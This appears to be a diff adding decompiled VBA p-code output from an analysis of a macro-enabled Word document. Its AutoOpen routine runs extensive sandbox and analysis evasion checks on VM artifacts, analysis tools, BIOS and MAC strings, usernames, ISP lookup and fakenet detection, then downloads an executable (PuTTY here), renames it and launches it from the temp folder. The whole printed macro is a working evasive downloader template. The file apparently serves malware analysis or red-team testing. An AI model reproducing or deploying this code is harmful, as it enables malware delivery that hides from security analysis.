@@ -1,0 +1,394 @@
+PCODE:project                                    , Decode          , project=1 source=word/vbaProject.bin
+PCODE:ThisDocument                              , Decode          , compiled_size=940, body_size=14, lines=1, instructions=1
+PCODE:NewMacros                                 , Decode          , compiled_size=23028, body_size=8206, lines=463, instructions=988
+PCODE:NewMacros:URLDownloadToFile:0             , Decompiled      , Sub URLDownloadToFile
+PCODE:NewMacros:AutoOpen:1                      , Decompiled      , Sub AutoOpen
+PCODE:NewMacros:AutoOpen:5                      , Decompiled      , d = false
+PCODE:NewMacros:AutoOpen:6                      , Decompiled      , tns = array("vmware", "vbox", "vmtools", "process explorer", "processhacker", "visual basic", "procmon", "visual basic", "fiddler", "wireshark")
+PCODE:NewMacros:AutoOpen:7                      , Decompiled      , ws = GetObject(pork("2vmic\\toor\\.\\\\:stmgmniw"))
+PCODE:NewMacros:AutoOpen:9                      , Declaration     , names As String
+PCODE:NewMacros:AutoOpen:10                     , Decompiled      , ReDim names(WordBasic.AppCount)
+PCODE:NewMacros:AutoOpen:12                     , Decompiled      , WordBasic.AppGetNames(names)
+PCODE:NewMacros:AutoOpen:14                     , Decompiled      , For Each n In names
+PCODE:NewMacros:AutoOpen:15                     , Decompiled      , For Each tn In tns
+PCODE:NewMacros:AutoOpen:16                     , Decompiled      , If (InStr(LCase(n), tn) > 0) Then
+PCODE:NewMacros:AutoOpen:17                     , Decompiled      , d = true
+PCODE:NewMacros:AutoOpen:18                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:19                     , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:20                     , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:22                     , Decompiled      , If d Then
+PCODE:NewMacros:AutoOpen:24                     , Decompiled      , comment "End"
+PCODE:NewMacros:AutoOpen:26                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:28                     , Decompiled      , If (WordBasic.AppCount < 10) Then
+PCODE:NewMacros:AutoOpen:30                     , Decompiled      , End
+PCODE:NewMacros:AutoOpen:32                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:33                     , Decompiled      , badName = false
+PCODE:NewMacros:AutoOpen:36                     , Decompiled      , If (ActiveDocument.Name <> "sandb.docm") Then
+PCODE:NewMacros:AutoOpen:37                     , Decompiled      , badName = true
+PCODE:NewMacros:AutoOpen:38                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:40                     , Decompiled      , If badName Then
+PCODE:NewMacros:AutoOpen:42                     , Decompiled      , comment "End"
+PCODE:NewMacros:AutoOpen:43                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:45                     , Decompiled      , hexchars = "0123456789abcdef"
+PCODE:NewMacros:AutoOpen:47                     , Decompiled      , C = 0
+PCODE:NewMacros:AutoOpen:49                     , Decompiled      , For i = 1 To (len ThisDocument.Name)
+PCODE:NewMacros:AutoOpen:50                     , Decompiled      , s = Mid(LCase(ThisDocument.Name), i, 1)
+PCODE:NewMacros:AutoOpen:52                     , Decompiled      , If (InStr(s, hexchars) > 0) Then
+PCODE:NewMacros:AutoOpen:53                     , Decompiled      , C = (C + 1)
+PCODE:NewMacros:AutoOpen:54                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:56                     , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:58                     , Decompiled      , If (C >= (((len ThisDocument.Name) - 5))) Then
+PCODE:NewMacros:AutoOpen:59                     , Decompiled      , End
+PCODE:NewMacros:AutoOpen:61                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:63                     , Decompiled      , badName = false
+PCODE:NewMacros:AutoOpen:64                     , Decompiled      , badNames = array("malware", "myapp", "sample", ".bin", "mlwr_", "Desktop")
+PCODE:NewMacros:AutoOpen:67                     , Decompiled      , For Each n In badNames
+PCODE:NewMacros:AutoOpen:68                     , Decompiled      , If (InStr(LCase(ActiveDocument.FullName), n) > 0) Then
+PCODE:NewMacros:AutoOpen:69                     , Decompiled      , badName = true
+PCODE:NewMacros:AutoOpen:70                     , Decompiled      , End
+PCODE:NewMacros:AutoOpen:71                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:72                     , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:74                     , Decompiled      , badTask = false
+PCODE:NewMacros:AutoOpen:75                     , Decompiled      , badTaskNames = array("vbox", "vmware", "vxstream", "autoit", "vmtools", "tcpview", "wireshark", "process explorer", "visual basic", "fiddler")
+PCODE:NewMacros:AutoOpen:77                     , Decompiled      , For Each Task In Application.Tasks
+PCODE:NewMacros:AutoOpen:79                     , Decompiled      , For Each badTaskName In badTaskNames
+PCODE:NewMacros:AutoOpen:80                     , Decompiled      , If (InStr(LCase(Task.Name), badTaskName) > 0) Then
+PCODE:NewMacros:AutoOpen:81                     , Decompiled      , badTask = true
+PCODE:NewMacros:AutoOpen:82                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:83                     , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:85                     , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:87                     , Decompiled      , If badTask Then
+PCODE:NewMacros:AutoOpen:89                     , Decompiled      , comment "End"
+PCODE:NewMacros:AutoOpen:90                     , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:92                     , Decompiled      , badCores = 0
+PCODE:NewMacros:AutoOpen:94                     , Decompiled      , objWMIService = GetObject(pork("2vmic\\toor\\.\\\\:stmgmniw"))
+PCODE:NewMacros:AutoOpen:95                     , Decompiled      , colItems = objWMIService.ExecQuery("Select * from Win32_Processor", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:97                     , Decompiled      , For Each objItem In colItems
+PCODE:NewMacros:AutoOpen:99                     , Decompiled      , If (objItem.NumberOfCores < 2) Then
+PCODE:NewMacros:AutoOpen:100                    , Decompiled      , badCores = true
+PCODE:NewMacros:AutoOpen:101                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:103                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:105                    , Decompiled      , If badCores Then
+PCODE:NewMacros:AutoOpen:107                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:108                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:110                    , Decompiled      , badBios = false
+PCODE:NewMacros:AutoOpen:111                    , Decompiled      , badBiosNames = array("virtualbox", "vmware", "kvm")
+PCODE:NewMacros:AutoOpen:113                    , Decompiled      , objWMIService = GetObject(pork("2vmic\\toor\\.\\\\:stmgmniw"))
+PCODE:NewMacros:AutoOpen:114                    , Decompiled      , colItems = objWMIService.ExecQuery("Select * from Win32_Bios", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:116                    , Decompiled      , For Each objItem In colItems
+PCODE:NewMacros:AutoOpen:118                    , Decompiled      , For Each badName In badBiosNames
+PCODE:NewMacros:AutoOpen:119                    , Decompiled      , If (InStr(LCase(objItem.SMBIOSBIOSVersion), badName) > 0) Then
+PCODE:NewMacros:AutoOpen:120                    , Decompiled      , badBios = true
+PCODE:NewMacros:AutoOpen:121                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:122                    , Decompiled      , If (InStr(LCase(objItem.SerialNumber), badName) > 0) Then
+PCODE:NewMacros:AutoOpen:123                    , Decompiled      , badBios = true
+PCODE:NewMacros:AutoOpen:124                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:125                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:127                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:129                    , Decompiled      , If badBios Then
+PCODE:NewMacros:AutoOpen:131                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:132                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:134                    , Decompiled      , badPNP = false
+PCODE:NewMacros:AutoOpen:135                    , Decompiled      , badPNPNames = array("VEN_80EE", "VEN_15AD")
+PCODE:NewMacros:AutoOpen:137                    , Decompiled      , objWMIService = GetObject(pork("2vmic\\toor\\.\\\\:stmgmniw"))
+PCODE:NewMacros:AutoOpen:138                    , Decompiled      , colItems = objWMIService.ExecQuery("Select * from Win32_PnPEntity", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:140                    , Decompiled      , For Each objItem In colItems
+PCODE:NewMacros:AutoOpen:142                    , Decompiled      , For Each badName In badPNPNames
+PCODE:NewMacros:AutoOpen:143                    , Decompiled      , If (InStr(LCase(objItem.DeviceId), badName) > 0) Then
+PCODE:NewMacros:AutoOpen:144                    , Decompiled      , badPNP = true
+PCODE:NewMacros:AutoOpen:145                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:146                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:148                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:150                    , Decompiled      , If badPNP Then
+PCODE:NewMacros:AutoOpen:151                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:152                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:154                    , Decompiled      , badUsername = false
+PCODE:NewMacros:AutoOpen:155                    , Decompiled      , badUsernames = array("admin", "malfind", "sandbox", "test")
+PCODE:NewMacros:AutoOpen:157                    , Decompiled      , objWMIService = GetObject(pork("2vmic\\toor\\.\\\\:stmgmniw"))
+PCODE:NewMacros:AutoOpen:158                    , Decompiled      , colItems = objWMIService.ExecQuery("Select * from Win32_ComputerSystem", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:160                    , Decompiled      , For Each objItem In colItems
+PCODE:NewMacros:AutoOpen:162                    , Decompiled      , For Each badName In badUsernames
+PCODE:NewMacros:AutoOpen:163                    , Decompiled      , If (InStr(LCase(objItem.UserName), badName) > 0) Then
+PCODE:NewMacros:AutoOpen:164                    , Decompiled      , badUsername = true
+PCODE:NewMacros:AutoOpen:165                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:166                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:168                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:170                    , Decompiled      , If badUsername Then
+PCODE:NewMacros:AutoOpen:172                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:173                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:175                    , Decompiled      , partOfDomain = false
+PCODE:NewMacros:AutoOpen:176                    , Decompiled      , objWMIService = GetObject(pork("2vmic\\toor\\.\\\\:stmgmniw"))
+PCODE:NewMacros:AutoOpen:177                    , Decompiled      , colItems = objWMIService.ExecQuery("Select * from Win32_ComputerSystem", <omitted>, 48)
+PCODE:NewMacros:AutoOpen:179                    , Decompiled      , For Each objItem In colItems
+PCODE:NewMacros:AutoOpen:180                    , Decompiled      , If objItem.partOfDomain Then
+PCODE:NewMacros:AutoOpen:181                    , Decompiled      , partOfDomain = true
+PCODE:NewMacros:AutoOpen:182                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:183                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:185                    , Decompiled      , If partOfDomain Then
+PCODE:NewMacros:AutoOpen:186                    , Decompiled      , comment "End"
+PCODE:NewMacros:AutoOpen:189                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:191                    , Decompiled      , badISP = false
+PCODE:NewMacros:AutoOpen:192                    , Decompiled      , badISPNames = array("Amazon", "Anonymous", "IBM", "Blue Coat Systems", "Cisco Systems", "Cloud", "Data Center", "Dedicated", "ESET", "FireEye", "Forcepoint", "Hetzner", "Hosted", "Hosting", "LeaseWeb", "Microsoft", "NForce", "OVH SAS", "Security", "Server", "Strong Technologies", "Trend Micro", "blackoakcomputers", "Datacamp", "Microsoft")
+PCODE:NewMacros:AutoOpen:194                    , Decompiled      , request = CreateObject("WinHttp.WinHttpRequest.5.1")
+PCODE:NewMacros:AutoOpen:197                    , Decompiled      , request.Open("GET", "https://www.maxmind.com/geoip/v2.1/city/me", false)
+PCODE:NewMacros:AutoOpen:198                    , Decompiled      , request.setRequestHeader("Referer", "https://www.maxmind.com/en/locate-my-ip-address")
+PCODE:NewMacros:AutoOpen:199                    , Decompiled      , request.setRequestHeader("User-Agent", "Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0)")
+PCODE:NewMacros:AutoOpen:200                    , Decompiled      , request.setRequestHeader("Host", "www.maxmind.com")
+PCODE:NewMacros:AutoOpen:201                    , Decompiled      , request.Send
+PCODE:NewMacros:AutoOpen:204                    , Decompiled      , For Each badName In badISPNames
+PCODE:NewMacros:AutoOpen:205                    , Decompiled      , If (InStr(request.responseText, badName) > 0) Then
+PCODE:NewMacros:AutoOpen:206                    , Decompiled      , badISP = true
+PCODE:NewMacros:AutoOpen:207                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:209                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:211                    , Decompiled      , If badISP Then
+PCODE:NewMacros:AutoOpen:212                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:214                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:216                    , Decompiled      , badMac = false
+PCODE:NewMacros:AutoOpen:217                    , Decompiled      , badMacNames = array("00:50:56", "00:0C:29", "00:05:69", "80:00:27", "00:1C:42", "00:16:3E")
+PCODE:NewMacros:AutoOpen:219                    , Decompiled      , objWMIService = GetObject(pork("2vmic\\toor\\.\\\\:stmgmniw"))
+PCODE:NewMacros:AutoOpen:220                    , Decompiled      , colAdapters = objWMIService.ExecQuery("Select * from Win32_NetworkAdapter")
+PCODE:NewMacros:AutoOpen:221                    , Decompiled      , For Each objAdapter In colAdapters
+PCODE:NewMacros:AutoOpen:223                    , Decompiled      , MACAddress = objAdapter.MACAddress
+PCODE:NewMacros:AutoOpen:224                    , Decompiled      , For Each badName In badMacNames
+PCODE:NewMacros:AutoOpen:225                    , Decompiled      , If (InStr(MACAddress, badName) > 0) Then
+PCODE:NewMacros:AutoOpen:226                    , Decompiled      , badMac = true
+PCODE:NewMacros:AutoOpen:227                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:229                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:230                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:231                    , Decompiled      , If badMac Then
+PCODE:NewMacros:AutoOpen:232                    , Decompiled      , comment "End"
+PCODE:NewMacros:AutoOpen:233                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:235                    , Decompiled      , comment "Set prosopite_laryngopharynx = GetObject(\"winmgmts:\").Get(\"Win32_PingStatus.Address=\'location.microsoft.com\',ResolveAddressName=True\")"
+PCODE:NewMacros:AutoOpen:236                    , Declaration     , oPing As Object
+PCODE:NewMacros:AutoOpen:237                    , Declaration     , objStatus As Object
+PCODE:NewMacros:AutoOpen:238                    , Declaration     , Host As String
+PCODE:NewMacros:AutoOpen:240                    , Decompiled      , Host = "location.microsoft.com"
+PCODE:NewMacros:AutoOpen:241                    , Decompiled      , comment "Set objPing = GetObject(\"winmgmts:\").Get(\"Win32_PingStatus.Address=\'\" & Host & \"\'\")"
+PCODE:NewMacros:AutoOpen:243                    , Decompiled      , objPing = GetObject("winmgmts:{impersonationLevel=impersonate}").ExecQuery((("Select * from Win32_PingStatus Where Address = \'" & Host) & "\'"))
+PCODE:NewMacros:AutoOpen:245                    , Decompiled      , For Each objStatus In objPing
+PCODE:NewMacros:AutoOpen:246                    , Decompiled      , comment "Select Case objStatus.StatusCode"
+PCODE:NewMacros:AutoOpen:247                    , Decompiled      , comment "Case 0: strResult = \"Connected\""
+PCODE:NewMacros:AutoOpen:248                    , Decompiled      , comment "Case 11001: strResult = \"Buffer too small\""
+PCODE:NewMacros:AutoOpen:249                    , Decompiled      , comment " Case 11002: strResult = \"Destination net unreachable\""
+PCODE:NewMacros:AutoOpen:250                    , Decompiled      , comment "Case 11003: strResult = \"Destination host unreachable\""
+PCODE:NewMacros:AutoOpen:251                    , Decompiled      , comment "Case 11004: strResult = \"Destination protocol unreachable\""
+PCODE:NewMacros:AutoOpen:252                    , Decompiled      , comment "Case 11005: strResult = \"Destination port unreachable\""
+PCODE:NewMacros:AutoOpen:253                    , Decompiled      , comment "Case 11006: strResult = \"No resources\""
+PCODE:NewMacros:AutoOpen:254                    , Decompiled      , comment "Case 11007: strResult = \"Bad option\""
+PCODE:NewMacros:AutoOpen:255                    , Decompiled      , comment "Case 11008: strResult = \"Hardware error\""
+PCODE:NewMacros:AutoOpen:256                    , Decompiled      , comment "Case 11009: strResult = \"Packet too big\""
+PCODE:NewMacros:AutoOpen:257                    , Decompiled      , comment "Case 11010: strResult = \"Request timed out\""
+PCODE:NewMacros:AutoOpen:258                    , Decompiled      , comment "Case 11011: strResult = \"Bad request\""
+PCODE:NewMacros:AutoOpen:259                    , Decompiled      , comment "Case 11012: strResult = \"Bad route\""
+PCODE:NewMacros:AutoOpen:260                    , Decompiled      , comment "Case 11013: strResult = \"Time-To-Live (TTL) expired transit\""
+PCODE:NewMacros:AutoOpen:261                    , Decompiled      , comment "Case 11014: strResult = \"Time-To-Live (TTL) expired reassembly\""
+PCODE:NewMacros:AutoOpen:262                    , Decompiled      , comment "Case 11015: strResult = \"Parameter problem\""
+PCODE:NewMacros:AutoOpen:263                    , Decompiled      , comment "Case 11016: strResult = \"Source quench\""
+PCODE:NewMacros:AutoOpen:264                    , Decompiled      , comment "Case 11017: strResult = \"Option too big\""
+PCODE:NewMacros:AutoOpen:265                    , Decompiled      , comment "Case 11018: strResult = \"Bad destination\""
+PCODE:NewMacros:AutoOpen:266                    , Decompiled      , comment "Case 11032: strResult = \"Negotiating IPSEC\""
+PCODE:NewMacros:AutoOpen:267                    , Decompiled      , comment "Case 11050: strResult = \"General failure\""
+PCODE:NewMacros:AutoOpen:268                    , Decompiled      , comment "Case Else: strResult = \"Unknown host\""
+PCODE:NewMacros:AutoOpen:269                    , Decompiled      , comment "End Select"
+PCODE:NewMacros:AutoOpen:270                    , Decompiled      , comment "Debug.Print strResult"
+PCODE:NewMacros:AutoOpen:272                    , Decompiled      , With objStatus
+PCODE:NewMacros:AutoOpen:273                    , Decompiled      , If IsNull(StatusCode) Then
+PCODE:NewMacros:AutoOpen:274                    , Decompiled      , fakenet = false
+PCODE:NewMacros:AutoOpen:275                    , Decompiled      , ElseIf (StatusCode = 0) Then
+PCODE:NewMacros:AutoOpen:275                    , Decompiled      , comment "domain exist and connected"
+PCODE:NewMacros:AutoOpen:276                    , Decompiled      , fakenet = true
+PCODE:NewMacros:AutoOpen:277                    , Decompiled      , ElseIf (StatusCode > 0) Then
+PCODE:NewMacros:AutoOpen:277                    , Decompiled      , comment "Domain exist not connected"
+PCODE:NewMacros:AutoOpen:278                    , Decompiled      , fakenet = false
+PCODE:NewMacros:AutoOpen:280                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:281                    , Decompiled      , End With
+PCODE:NewMacros:AutoOpen:283                    , Decompiled      , Next
+PCODE:NewMacros:AutoOpen:287                    , Decompiled      , If fakenet Then
+PCODE:NewMacros:AutoOpen:288                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:290                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:292                    , Decompiled      , If (Application.Tasks.Count < 3) Then
+PCODE:NewMacros:AutoOpen:294                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:296                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:298                    , Decompiled      , FakePc = false
+PCODE:NewMacros:AutoOpen:299                    , Decompiled      , If (Environ("userdomain") = LCase(Environ("computername"))) Then
+PCODE:NewMacros:AutoOpen:300                    , Decompiled      , FakePc = true
+PCODE:NewMacros:AutoOpen:301                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:303                    , Decompiled      , If FakePc Then
+PCODE:NewMacros:AutoOpen:304                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:305                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:307                    , Decompiled      , If (Application.RecentFiles.Count < 3) Then
+PCODE:NewMacros:AutoOpen:309                    , Decompiled      , End
+PCODE:NewMacros:AutoOpen:310                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:312                    , Declaration     , downloadPath As String
+PCODE:NewMacros:AutoOpen:313                    , Declaration     , oStream As Object
+PCODE:NewMacros:AutoOpen:314                    , Declaration     , result As Integer
+PCODE:NewMacros:AutoOpen:315                    , Declaration     , myURL As String
+PCODE:NewMacros:AutoOpen:316                    , Declaration     , Folder As String
+PCODE:NewMacros:AutoOpen:318                    , Decompiled      , Folder = Dir((Environ("tmp") + "\\Main Folder"), vbDirectory)
+PCODE:NewMacros:AutoOpen:320                    , Decompiled      , If (Folder = vbNullString) Then
+PCODE:NewMacros:AutoOpen:321                    , Decompiled      , MkDir(((Environ("tmp") + "\\Main Folder")))
+PCODE:NewMacros:AutoOpen:322                    , Decompiled      , MkDir(((Environ("tmp") + "\\Main Folder\\x86")))
+PCODE:NewMacros:AutoOpen:323                    , Decompiled      , MkDir(((Environ("tmp") + "\\Main Folder\\x64")))
+PCODE:NewMacros:AutoOpen:324                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:325                    , Decompiled      , downloadPath = ((Environ("tmp") + "\\\\") & "testing.txt")
+PCODE:NewMacros:AutoOpen:326                    , Decompiled      , myURL = "https://the.earth.li/~sgtatham/putty/latest/w32/putty.exe"
+PCODE:NewMacros:AutoOpen:327                    , Declaration     , WinHttpReq3 As Object
+PCODE:NewMacros:AutoOpen:328                    , Decompiled      , WinHttpReq3 = CreateObject("WinHttp.WinHttpRequest.5.1")
+PCODE:NewMacros:AutoOpen:329                    , Decompiled      , comment "WinHttpReq3.setOption(2) = 13056 \'Ignore cert errors"
+PCODE:NewMacros:AutoOpen:330                    , Decompiled      , WinHttpReq3.Open("GET", myURL, false)
+PCODE:NewMacros:AutoOpen:331                    , Decompiled      , WinHttpReq3.setRequestHeader("User-Agent", "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.0)")
+PCODE:NewMacros:AutoOpen:332                    , Decompiled      , WinHttpReq3.Send
+PCODE:NewMacros:AutoOpen:334                    , Decompiled      , If (WinHttpReq3.Status = 200) Then
+PCODE:NewMacros:AutoOpen:335                    , Decompiled      , oStream = CreateObject("ADODB.Stream")
+PCODE:NewMacros:AutoOpen:336                    , Decompiled      , oStream.Open
+PCODE:NewMacros:AutoOpen:337                    , Decompiled      , oStream.Type = 1
+PCODE:NewMacros:AutoOpen:338                    , Decompiled      , oStream.Write(WinHttpReq3.ResponseBody)
+PCODE:NewMacros:AutoOpen:339                    , Decompiled      , oStream.SaveToFile(downloadPath, 2)
+PCODE:NewMacros:AutoOpen:339                    , Decompiled      , comment "1 = no overwrite, 2 = overwrite (will not work with file attrs)"
+PCODE:NewMacros:AutoOpen:340                    , Decompiled      , oStream.Close
+PCODE:NewMacros:AutoOpen:341                    , Decompiled      , End If
+PCODE:NewMacros:AutoOpen:342                    , Declaration     , try As String
+PCODE:NewMacros:AutoOpen:343                    , Declaration     , rnm As String
+PCODE:NewMacros:AutoOpen:345                    , Decompiled      , try = "exe.gnitset\\"
+PCODE:NewMacros:AutoOpen:346                    , Decompiled      , try = pork("exe.gnitset\\")
+PCODE:NewMacros:AutoOpen:347                    , Decompiled      , realPath = ((Environ("tmp") + "\\\\") & try)
+PCODE:NewMacros:AutoOpen:349                    , Decompiled      , rnm = RenameFileOrDir((Environ("tmp") + "\\testing.txt"), (Environ("tmp") + try))
+PCODE:NewMacros:AutoOpen:351                    , Declaration     , ShellApp As Object
+PCODE:NewMacros:AutoOpen:352                    , Decompiled      , ShellApp = CreateObject("shell.application")
+PCODE:NewMacros:AutoOpen:353                    , Decompiled      , ShellApp.Open((Environ("TMP") + try))
+PCODE:NewMacros:AutoOpen:359                    , Decompiled      , End Sub
+PCODE:NewMacros:RenameFileOrDir:361             , Decompiled      , Sub RenameFileOrDir
+PCODE:NewMacros:RenameFileOrDir:363             , Decompiled      , On Error GoTo PROC_ERR
+PCODE:NewMacros:RenameFileOrDir:365             , Declaration     , fRenameOK As Boolean
+PCODE:NewMacros:RenameFileOrDir:366             , Declaration     , fRemoveTarget As Boolean
+PCODE:NewMacros:RenameFileOrDir:367             , Declaration     , strFirstDrive As String
+PCODE:NewMacros:RenameFileOrDir:368             , Declaration     , strSecondDrive As String
+PCODE:NewMacros:RenameFileOrDir:369             , Declaration     , fOK As Boolean
+PCODE:NewMacros:RenameFileOrDir:371             , Decompiled      , If (not ((((((len strSource) = 0)) or (((len strTarget) = 0))) or ((not (FileOrDirExists(strSource))))))) Then
+PCODE:NewMacros:RenameFileOrDir:373             , Decompiled      , comment " Check if the target exists"
+PCODE:NewMacros:RenameFileOrDir:374             , Decompiled      , If FileOrDirExists(strTarget) Then
+PCODE:NewMacros:RenameFileOrDir:376             , Decompiled      , If fOverwriteTarget Then
+PCODE:NewMacros:RenameFileOrDir:377             , Decompiled      , fRemoveTarget = true
+PCODE:NewMacros:RenameFileOrDir:378             , Decompiled      , Else
+PCODE:NewMacros:RenameFileOrDir:379             , Decompiled      , If (MsgBox("Do you wish to overwrite the target file?", (vbExclamation + vbYesNo), "Overwrite confirmation") = vbYes) Then
+PCODE:NewMacros:RenameFileOrDir:380             , Decompiled      , fRemoveTarget = true
+PCODE:NewMacros:RenameFileOrDir:381             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:382             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:384             , Decompiled      , If fRemoveTarget Then
+PCODE:NewMacros:RenameFileOrDir:385             , Decompiled      , comment " Check that it\'s not a directory"
+PCODE:NewMacros:RenameFileOrDir:386             , Decompiled      , If ((((GetAttr(strTarget) and vbDirectory))) <> vbDirectory) Then
+PCODE:NewMacros:RenameFileOrDir:387             , Decompiled      , Kill(strTarget)
+PCODE:NewMacros:RenameFileOrDir:388             , Decompiled      , fRenameOK = true
+PCODE:NewMacros:RenameFileOrDir:389             , Decompiled      , Else
+PCODE:NewMacros:RenameFileOrDir:390             , Decompiled      , MsgBox("Cannot overwrite a directory", vbOKOnly, "Cannot perform operation")
+PCODE:NewMacros:RenameFileOrDir:391             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:392             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:393             , Decompiled      , Else
+PCODE:NewMacros:RenameFileOrDir:394             , Decompiled      , comment " The target does not exist"
+PCODE:NewMacros:RenameFileOrDir:395             , Decompiled      , comment " Check if source is a directory"
+PCODE:NewMacros:RenameFileOrDir:396             , Decompiled      , If ((((GetAttr(strSource) and vbDirectory)) = vbDirectory)) Then
+PCODE:NewMacros:RenameFileOrDir:397             , Decompiled      , comment " Source is a directory, see if drives are the same"
+PCODE:NewMacros:RenameFileOrDir:398             , Decompiled      , strFirstDrive = Left(strSource, InStr(strSource, ":\\"))
+PCODE:NewMacros:RenameFileOrDir:399             , Decompiled      , strSecondDrive = Left(strTarget, InStr(strTarget, ":\\"))
+PCODE:NewMacros:RenameFileOrDir:400             , Decompiled      , If (strFirstDrive = strSecondDrive) Then
+PCODE:NewMacros:RenameFileOrDir:401             , Decompiled      , fRenameOK = true
+PCODE:NewMacros:RenameFileOrDir:402             , Decompiled      , Else
+PCODE:NewMacros:RenameFileOrDir:403             , Decompiled      , MsgBox("Cannot rename directories across drives", vbOKOnly, "Cannot perform operation")
+PCODE:NewMacros:RenameFileOrDir:404             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:405             , Decompiled      , Else
+PCODE:NewMacros:RenameFileOrDir:406             , Decompiled      , comment " It\'s a file, ok to proceed"
+PCODE:NewMacros:RenameFileOrDir:407             , Decompiled      , fRenameOK = true
+PCODE:NewMacros:RenameFileOrDir:408             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:409             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:411             , Decompiled      , If fRenameOK Then
+PCODE:NewMacros:RenameFileOrDir:412             , Decompiled      , Name strSource, strTarget
+PCODE:NewMacros:RenameFileOrDir:413             , Decompiled      , fOK = true
+PCODE:NewMacros:RenameFileOrDir:414             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:415             , Decompiled      , End If
+PCODE:NewMacros:RenameFileOrDir:417             , Decompiled      , RenameFileOrDir = fOK
+PCODE:NewMacros:RenameFileOrDir:419             , Decompiled      , PROC_EXIT:
+PCODE:NewMacros:RenameFileOrDir:420             , Decompiled      , Exit Function
+PCODE:NewMacros:RenameFileOrDir:422             , Decompiled      , PROC_ERR:
+PCODE:NewMacros:RenameFileOrDir:423             , Decompiled      , MsgBox(((("Error: " & Err.Number) & ". ") & Err.Description), <omitted>, "RenameFileOrDir")
+PCODE:NewMacros:RenameFileOrDir:424             , Decompiled      , Resume PROC_EXIT
+PCODE:NewMacros:RenameFileOrDir:425             , Decompiled      , End Sub
+PCODE:NewMacros:FileOrDirExists:428             , Decompiled      , Sub FileOrDirExists
+PCODE:NewMacros:FileOrDirExists:429             , Declaration     , intLen As Integer
+PCODE:NewMacros:FileOrDirExists:430             , Declaration     , fReturn As Boolean
+PCODE:NewMacros:FileOrDirExists:432             , Decompiled      , fReturn = false
+PCODE:NewMacros:FileOrDirExists:434             , Decompiled      , If (strDest <> vbNullString) Then
+PCODE:NewMacros:FileOrDirExists:435             , Decompiled      , On Error Resume Next
+PCODE:NewMacros:FileOrDirExists:436             , Decompiled      , intLen = (len Dir(strDest, (vbDirectory + vbNormal)))
+PCODE:NewMacros:FileOrDirExists:437             , Decompiled      , On Error GoTo PROC_ERR
+PCODE:NewMacros:FileOrDirExists:438             , Decompiled      , fReturn = (((not Err) and (intLen > 0)))
+PCODE:NewMacros:FileOrDirExists:439             , Decompiled      , End If
+PCODE:NewMacros:FileOrDirExists:441             , Decompiled      , PROC_EXIT:
+PCODE:NewMacros:FileOrDirExists:442             , Decompiled      , FileOrDirExists = fReturn
+PCODE:NewMacros:FileOrDirExists:443             , Decompiled      , Exit Function
